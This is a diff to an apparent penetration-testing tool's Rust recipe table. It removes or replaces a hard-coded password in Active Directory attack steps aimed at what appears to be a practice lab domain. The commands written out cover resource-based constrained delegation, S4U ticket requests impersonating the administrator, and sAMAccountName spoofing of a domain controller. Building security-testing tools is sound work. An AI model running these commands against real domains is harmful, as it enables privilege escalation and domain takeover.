@@ -335,14 +335,14 @@ pub const RECIPES: &[Recipe] = &[
             Step {
                 title: "2) Set msDS-AllowedToActOnBehalfOfOtherIdentity on the victim",
                 commands: &[
-                    "ovt exploit rbcd --target-dn \"CN=WINTERSVS,CN=Computers,DC=sevenkingdoms,DC=local\" --attacker \"ATTACKERPC$\" --password Exploit123!",
+                    "ovt exploit rbcd --target-dn \"CN=WINTERSVS,CN=Computers,DC=sevenkingdoms,DC=local\" --attacker \"ATTACKERPC$\""
                 ],
                 note: "Write the allowed-to-act SID blob on the delegate target.",
             },
             Step {
                 title: "3) S4U2Self + S4U2Proxy with the attacker machine account",
                 commands: &[
-                    "ovt kerberos get-tgs -H 192.168.57.10 -d sevenkingdoms.local -u ATTACKERPC$ -p Exploit123! --spn \"cifs/WINTERSVS.sevenkingdoms.local\" --impersonate administrator",
+                    "ovt kerberos get-tgs -H 192.168.57.10 -d sevenkingdoms.local -u ATTACKERPC$ -p <GENERATED_PASSWORD> --spn \"cifs/WINTERSVS.sevenkingdoms.local\" --impersonate administrator",
                 ],
                 note: "With AllowedToAct set, the machine account gets a ticket-to-self on behalf of the impersonated user -- the classic RBCD finish.",
             },
@@ -392,7 +392,7 @@ pub const RECIPES: &[Recipe] = &[
             },
             Step {
                 title: "2) Manual sAMNameSpoof route",
-                commands: &["ovt exploit samnamespoof --dc-sam \"DC01$\" --password Exploit123!"],
+                commands: &["ovt exploit samnamespoof --dc-sam \"DC01$\""],
                 note: "Renames account to match DC name; KDC ticket confusion follows; cleanup removes the artifact.",
             },
             Step {
